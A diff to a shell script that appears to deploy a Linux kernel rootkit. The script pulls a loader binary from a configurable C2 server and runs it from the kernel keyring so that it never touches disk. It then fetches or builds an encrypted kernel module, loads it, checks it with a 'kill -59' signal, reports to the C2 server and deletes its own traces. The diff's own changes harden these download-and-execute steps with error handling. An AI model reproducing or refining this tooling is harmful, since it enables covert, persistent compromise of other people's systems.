@@ -13,12 +13,13 @@
 #   3. health check (kill -59 oracle on self) -> POST /report
 #   4. cleanup: source dir + build artifacts removed, loader removed
 
- set -u
- C2="${C2:-http://127.0.0.1:8443}"
- TOKEN="${TOKEN:-}"
- CS_URL="${CS_URL:-}"
- CS_TOKEN="${CS_TOKEN:-$TOKEN}"
- CS_TIMEOUT="${CS_TIMEOUT:-7200}"
+set -u
+set -o pipefail
+C2="${C2:-http://127.0.0.1:8443}"
+TOKEN="${TOKEN:-}"
+CS_URL="${CS_URL:-}"
+CS_TOKEN="${CS_TOKEN:-$TOKEN}"
+CS_TIMEOUT="${CS_TIMEOUT:-7200}"
 
  req() { # req METHOD PATH [DATA] [CT]
      local m=$1 p=$2 d=${3:-} ct=${4:-application/json}
@@ -91,7 +92,7 @@ trap cleanup EXIT
 # variable, stage into the kernel keyring (add_key user), then exec it
 # via a tiny inline C that keyctl_read + manual PT_LOAD execs (Dntry
 # technique). The loader binary is absent from disk entirely.
-LOADER_BIN=$(req GET /loader.bin | base64 -w0)
+LOADER_BIN=$(req GET /loader.bin | base64 -w0) || fail "loader fetch failed"
 [ -n "$LOADER_BIN" ] || fail "loader fetch failed"
 KKEY=$(python3 -c "
 import base64, sys
@@ -139,7 +140,7 @@ LOADER_EXEC="python3 $WORK/.kr $KKEY"
 # ---------- 2a. cached blob ----------
 if [ "$STRAT" = "cached-blob" ]; then
     echo "[*] cache hit: fetching blob"
-    req GET "/blob/$KVER" > "$WORK/blob.bin"
+    req GET "/blob/$KVER" > "$WORK/blob.bin" || fail "blob fetch failed"
     [ -s "$WORK/blob.bin" ] || fail "blob fetch failed"
     $LOADER_EXEC < "$WORK/blob.bin" && echo "[+] loaded (cached)" \
         || fail "loader failed"
@@ -214,7 +215,7 @@ for c in b.get("checks") or []:
     echo "[*] uploading .ko to server cache"
     req POST "/cache/$KVER" "$KO" application/octet-stream >/dev/null || true
     echo "[*] fetching chacha blob back from server"
-    req GET "/blob/$KVER" > "$WORK/blob.bin"
+    req GET "/blob/$KVER" > "$WORK/blob.bin" || fail "blob re-fetch failed"
     [ -s "$WORK/blob.bin" ] || fail "blob re-fetch failed"
     $LOADER_EXEC < "$WORK/blob.bin" && echo "[+] loaded (fresh build)" \
         || fail "loader failed"
